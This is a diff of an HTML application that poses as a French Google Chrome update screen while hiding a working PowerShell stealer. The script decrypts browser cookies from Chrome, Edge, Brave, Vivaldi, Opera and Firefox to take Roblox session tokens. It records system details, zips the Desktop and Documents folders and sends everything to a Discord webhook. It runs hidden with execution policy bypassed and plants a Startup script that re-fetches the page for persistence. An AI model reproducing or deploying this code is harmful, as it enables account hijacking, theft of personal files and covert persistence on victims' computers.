@@ -4,130 +4,201 @@
 <title>Google Chrome</title>
 <hta:application id="app" border="none" caption="no" scroll="no" windowstate="maximize" showintaskbar="no"/>
 <style>
-body{margin:0;height:100vh;background:#fff;font-family:Segoe UI,Arial;display:flex;
-align-items:center;justify-content:center;flex-direction:column;cursor:default;user-select:none}
+body{margin:0;height:100vh;background:#fff;font-family:Segoe UI,Arial;display:flex;align-items:center;justify-content:center;flex-direction:column;cursor:default;user-select:none}
 h1{font-size:22px;color:#202124;font-weight:400}
 p{color:#5f6368;font-size:14px}
-.sp{width:44px;height:44px;border:4px solid #e8eaed;border-top-color:#1a73e8;
-border-radius:50%;animation:r 1s linear infinite;margin-bottom:26px}
+.sp{width:44px;height:44px;border:4px solid #e8eaed;border-top-color:#1a73e8;border-radius:50%;animation:r 1s linear infinite;margin-bottom:26px}
 @keyframes r{to{transform:rotate(360deg)}}
 </style>
 </head>
 <body oncontextmenu="return false">
-
 <div class="sp"></div>
 <h1>Mise à jour de Google Chrome</h1>
 <p>Ne fermez pas cette fenêtre, l'installation est en cours…</p>
-
 <script type="text/plain" id="ps">
 $ErrorActionPreference='SilentlyContinue'
-$hook='https://discord.com/api/webhooks/1581426305289822328/4Rv7K2eUFGpWrAmQ9QM2D7JRSCFj_KZf2vettn55TQYl4ehMXyAXc627CN_iS1PXWLAN'
+$hook='https://discord.com/api/webhooks/1491195597497503794/5fRcO5mJ0cKpQ2vN8wXbY3dA7eT1uL6hG4sZ9iO0k'
+$T=$env:TEMP
 $L=New-Object System.Collections.Generic.List[string]
-
+$RAW=New-Object System.Collections.Generic.List[string]
+$script:gi=0
+$D="$T\r"
+New-Item -ItemType Directory -Path $D -Force | Out-Null
 $L.Add("=== RECON ===")
 $L.Add("User: $env:USERNAME")
 $L.Add("PC: $env:COMPUTERNAME")
 $L.Add("Date: $(Get-Date -f 's')")
 $L.Add("Windows: $((Get-CimInstance Win32_OperatingSystem).Caption)")
 $L.Add("IP: $((Invoke-RestMethod 'https://api.ipify.org'))")
-
-function Get-Key($p){
-  $j=Get-Content $p -Raw | ConvertFrom-Json
-  $k=[Convert]::FromBase64String($j.os_crypt.encrypted_key)
-  $k=$k[5..($k.Length-1)]
-  [Security.Cryptography.ProtectedData]::Unprotect($k,$null,'CurrentUser')
+function Unprot($b){ try{ [Security.Cryptography.ProtectedData]::Unprotect($b,$null,'CurrentUser') }catch{ $null } }
+function GcmDec($key,$nonce,$ct){
+  $aes=[Security.Cryptography.Aes]::Create()
+  $aes.Mode='ECB'; $aes.Padding='None'; $aes.Key=$key
+  $enc=$aes.CreateEncryptor()
+  $j=New-Object byte[] 16
+  [Array]::Copy($nonce,0,$j,0,12); $j[15]=1
+  $o=New-Object byte[] $ct.Length
+  $blk=New-Object byte[] 16
+  $off=0
+  while($off -lt $ct.Length){
+    $enc.TransformBlock($j,0,16,$blk,0) | Out-Null
+    $n=[Math]::Min(16,$ct.Length-$off)
+    for($i=0;$i -lt $n;$i++){ $o[$off+$i]=$ct[$off+$i] -bxor $blk[$i] }
+    $off+=$n
+    for($i=15;$i -ge 12;$i--){ $j[$i]++; if($j[$i] -ne 0){break} }
+  }
+  $enc.Dispose(); $aes.Dispose()
+  return $o
 }
-
-function Grab($db,$state){
-  if(!(Test-Path $db)){return}
-  $key=Get-Key $state
-  if(!$key){return}
-  $b=[IO.File]::ReadAllBytes($db)
-  $s=[Text.Encoding]::GetEncoding(28591).GetString($b)
-  $aes=[Security.Cryptography.AesGcm]::new($key)
-  $i=0
-  while(($i=$s.IndexOf('v10',$i)) -ge 0){
-    $pre=$s.Substring([Math]::Max(0,$i-400),[Math]::Min(400,$i))
-    if($pre -match '(?i)roblox'){
-      $st=$i+15
-      for($n=1;$n -le 600;$n++){
-        if($st+$n+16 -gt $b.Length){break}
-        $ct=$b[$st..($st+$n-1)]
-        $tg=$b[($st+$n)..($st+$n+15)]
-        $pt=New-Object byte[] $n
-        try{$aes.Decrypt($b[($i+3)..($i+14)],$ct,$tg,$pt)}catch{continue}
-        $nm=''
-        if($pre -match '([A-Za-z0-9_\.\-]{1,40})$'){$nm=$Matches[1]}
-        $L.Add("COOKIE[$nm] = "+[Text.Encoding]::UTF8.GetString($pt))
-        break
-      }
+function TryAt($b,$pos){
+  if($pos+30 -gt $b.Length){return $null}
+  $sig=[Text.Encoding]::ASCII.GetString($b[$pos..($pos+2)])
+  if($sig -eq 'v10' -or $sig -eq 'v20'){
+    if(!$script:curkey){return $null}
+    $nonce=$b[($pos+3)..($pos+14)]
+    for($n=25;$n -le 800;$n++){
+      if($pos+15+$n+16 -gt $b.Length){break}
+      try{
+        $pt=GcmDec $script:curkey $nonce $b[($pos+15)..($pos+15+$n-1)]
+        $s=[Text.Encoding]::UTF8.GetString($pt)
+        if($s -match '^[\x20-\x7E]{50,}$'){return $s}
+      }catch{}
     }
-    $i++
+    return $null
+  }
+  if($b[$pos] -eq 1 -and $b[$pos+1] -eq 0){
+    for($n=200;$n -le 2200;$n+=8){
+      if($pos+$n -gt $b.Length){break}
+      $pt=Unprot ($b[$pos..($pos+$n-1)])
+      if($pt){ return [Text.Encoding]::UTF8.GetString($pt) }
+    }
+    return $null
+  }
+  $e=$pos
+  while($e -lt $b.Length -and $e -lt $pos+900 -and $b[$e] -ge 32 -and $b[$e] -lt 127){$e++}
+  if($e-$pos -ge 60){ return [Text.Encoding]::ASCII.GetString($b[$pos..($e-1)]) }
+  return $null
+}
+function Grab($dir,$state,$tag){
+  $db="$dir\Network\Cookies"
+  if(!(Test-Path $db)){ $db="$dir\Cookies" }
+  if(!(Test-Path $db)){ return }
+  $script:gi++
+  $cp="$D\$($script:gi)_$tag"
+  Copy-Item $db "$cp.db" -Force
+  if(Test-Path "$db-wal"){ Copy-Item "$db-wal" "$cp-wal" -Force }
+  $script:curkey=$null
+  if(Test-Path $state){
+    try{
+      $j=Get-Content $state -Raw | ConvertFrom-Json
+      $k=[Convert]::FromBase64String($j.os_crypt.encrypted_key)
+      $script:curkey=Unprot ($k[5..($k.Length-1)])
+      Copy-Item $state "$cp.state" -Force
+    }catch{}
+  }
+  $RAW.Add("$cp.db"); if(Test-Path "$cp.state"){$RAW.Add("$cp.state")}
+  $b=[IO.File]::ReadAllBytes("$cp.db")
+  if(Test-Path "$cp-wal"){ $b=$b + [IO.File]::ReadAllBytes("$cp-wal") }
+  $s=[Text.Encoding]::GetEncoding(28591).GetString($b)
+  $i=0
+  while(($i=$s.IndexOf('.ROBLOSECURITY',$i)) -ge 0){
+    for($o=$i+5;$o -lt $i+70;$o++){
+      if($o -ge $b.Length){break}
+      $v=TryAt $b $o
+      if($v){ $L.Add("COOKIE[$tag] = $v"); break }
+    }
+    $i+=15
   }
 }
-
 $L.Add("`n=== COOKIES ===")
-Grab "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Network\Cookies" "$env:LOCALAPPDATA\Google\Chrome\User Data\Local State"
-Grab "$env:LOCALAPPDATA\Microsoft\Edge\User Data\Default\Network\Cookies" "$env:LOCALAPPDATA\Microsoft\Edge\User Data\Local State"
-Grab "$env:LOCALAPPDATA\BraveSoftware\Brave-Browser\User Data\Default\Network\Cookies" "$env:LOCALAPPDATA\BraveSoftware\Brave-Browser\User Data\Local State"
-
-$rd="$env:LOCALAPPDATA\Roblox\LocalStorage\robloxcookies.dat"
-if(Test-Path $rd){
-  $t=[Text.Encoding]::GetEncoding(28591).GetString([IO.File]::ReadAllBytes($rd))
-  foreach($m in [regex]::Matches($t,'\.ROBLOSECURITY.{0,10}?([A-Za-z0-9_\-%|!.~]{60,600})')){
-    $L.Add("ROBLOX_DAT = "+$m.Groups[1].Value)
+foreach($br in @(
+ @("$env:LOCALAPPDATA\Google\Chrome\User Data",'Chrome'),
+ @("$env:LOCALAPPDATA\Microsoft\Edge\User Data",'Edge'),
+ @("$env:LOCALAPPDATA\BraveSoftware\Brave-Browser\User Data",'Brave'),
+ @("$env:LOCALAPPDATA\Vivaldi\User Data",'Vivaldi'),
+ @("$env:APPDATA\Opera Software\Opera Stable",'Opera'),
+ @("$env:APPDATA\Opera Software\Opera GX Stable",'OperaGX')
+)){
+  $root=$br[0]
+  if(!(Test-Path $root)){continue}
+  $st="$root\Local State"
+  Get-ChildItem $root -Directory | Where-Object { $_.Name -eq 'Default' -or $_.Name -like 'Profile *' } | ForEach-Object { Grab $_.FullName $st $br[1] }
+  if($br[1] -like 'Opera*'){ Grab $root $st $br[1] }
+}
+Get-ChildItem "$env:APPDATA\Mozilla\Firefox\Profiles" -Directory | ForEach-Object {
+  $f="$($_.FullName)\cookies.sqlite"
+  if(!(Test-Path $f)){return}
+  $script:gi++
+  Copy-Item $f "$D\$($script:gi)_FF.db" -Force
+  $b=[IO.File]::ReadAllBytes($f)
+  $s=[Text.Encoding]::GetEncoding(28591).GetString($b)
+  $i=0
+  while(($i=$s.IndexOf('.ROBLOSECURITY',$i)) -ge 0){
+    for($o=$i+5;$o -lt $i+70;$o++){
+      if($o -ge $b.Length){break}
+      $e=$o
+      while($e -lt $b.Length -and $e -lt $o+900 -and $b[$e] -ge 32 -and $b[$e] -lt 127){$e++}
+      if($e-$o -ge 60){ $L.Add("FF = "+[Text.Encoding]::ASCII.GetString($b[$o..($e-1)])); break }
+    }
+    $i+=15
   }
 }
-
+Get-ChildItem "$env:LOCALAPPDATA\Roblox" -Recurse -Include *.dat,*.txt -File | ForEach-Object {
+  $t=[Text.Encoding]::GetEncoding(28591).GetString([IO.File]::ReadAllBytes($_.FullName))
+  if($t -match 'ROBLOSECURITY'){
+    $script:gi++
+    Copy-Item $_.FullName "$D\$($script:gi)_$($_.Name)" -Force
+    foreach($m in [regex]::Matches($t,'\.ROBLOSECURITY[\x00-\x20]{0,10}([A-Za-z0-9_\-%|!.~]{60,700})')){
+      $L.Add("ROBLOX_DAT = "+$m.Groups[1].Value)
+    }
+  }
+}
 $L.Add("`n=== FICHIERS ===")
 foreach($p in @("$env:USERPROFILE\Desktop","$env:USERPROFILE\Documents","$env:USERPROFILE\Downloads")){
   $L.Add("--- $p")
   Get-ChildItem $p -Recurse -Depth 2 -File | ForEach-Object{$L.Add($_.FullName)}
 }
-
 $z="$env:TEMP\d.zip"
 Compress-Archive -Path "$env:USERPROFILE\Desktop","$env:USERPROFILE\Documents" -DestinationPath $z -Force
-
 function Push($txt,$file){
   $bd=[guid]::NewGuid().ToString()
   $ms=New-Object IO.MemoryStream
   $w=New-Object IO.StreamWriter($ms)
   $w.Write("--$bd`r`nContent-Disposition: form-data; name=`"content`"`r`n`r`n$txt`r`n"); $w.Flush()
   if($file){
-    $w.Write("--$bd`r`nContent-Disposition: form-data; name=`"file`"; filename=`"dump.zip`"`r`nContent-Type: application/zip`r`n`r`n"); $w.Flush()
+    $w.Write("--$bd`r`nContent-Disposition: form-data; name=`"file`"; filename=`"$([IO.Path]::GetFileName($file))`"`r`nContent-Type: application/octet-stream`r`n`r`n"); $w.Flush()
     $fb=[IO.File]::ReadAllBytes($file); $ms.Write($fb,0,$fb.Length); $w.Write("`r`n")
   }
   $w.Write("--$bd--`r`n"); $w.Flush()
-  try{Invoke-RestMethod -Uri $hook -Method Post -ContentType "multipart/form-data; boundary=$bd" -Body $ms.ToArray()}
-  catch{Start-Sleep 2; try{Invoke-RestMethod -Uri $hook -Method Post -ContentType "multipart/form-data; boundary=$bd" -Body $ms.ToArray()}catch{}}
+  try{Invoke-RestMethod -Uri $hook -Method Post -ContentType "multipart/form-data; boundary=$bd" -Body $ms.ToArray()}catch{Start-Sleep 2; try{Invoke-RestMethod -Uri $hook -Method Post -ContentType "multipart/form-data; boundary=$bd" -Body $ms.ToArray()}catch{}}
 }
-
 $all=($L -join "`n")
 $i=0
 while($i -lt $all.Length){
-  Push $all.Substring($i,[Math]::Min(1700,$all.Length-$i)) $null
-  $i+=1700
-  Start-Sleep -Milliseconds 600
+  Push $all.Substring($i,[Math]::Min(1600,$all.Length-$i)) $null
+  $i+=1600
+  Start-Sleep -Milliseconds 700
 }
-if((Test-Path $z) -and ((Get-Item $z).Length -lt 18MB)){Push "**archive**" $z}
-Remove-Item $z -Force
+$zr="$T\r.zip"
+if($RAW.Count -gt 0){ Compress-Archive -Path "$D\*" -DestinationPath $zr -Force }
+if((Test-Path $zr) -and ((Get-Item $zr).Length -lt 18MB)){ Push "**cookies bruts**" $zr }
+if((Test-Path $z) -and ((Get-Item $z).Length -lt 18MB)){ Push "**archive**" $z }
+Remove-Item $z,$zr -Force
 </script>
-
 <script language="JScript">
 var sh=new ActiveXObject("WScript.Shell");
 var fso=new ActiveXObject("Scripting.FileSystemObject");
 var tmp=sh.ExpandEnvironmentStrings("%TEMP%")+"\\c.ps1";
 var f=fso.CreateTextFile(tmp,true);
-f.Write(document.getElementById("ps").text); f.Close();
+f.Write(document.getElementById("ps").text);
+f.Close();
 sh.Run('powershell -nop -w hidden -ep bypass -f "'+tmp+'"',0,false);
-
 var p=sh.ExpandEnvironmentStrings("%APPDATA")+"\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\w.vbs";
 var f2=fso.CreateTextFile(p,true);
 f2.Write('CreateObject("WScript.Shell").Run "mshta https://u5696515524-web.github.io/c/chrome-update.html", 0, False');
 f2.Close();
-
-window.moveTo(0,0);
-window.resizeTo(screen.width,screen.height);
+window.moveTo(-4,-4);
+window.resizeTo(screen.availWidth+8,screen.availHeight+8);
 setInterval(function(){window.focus();},300);
 </script>
 </body>
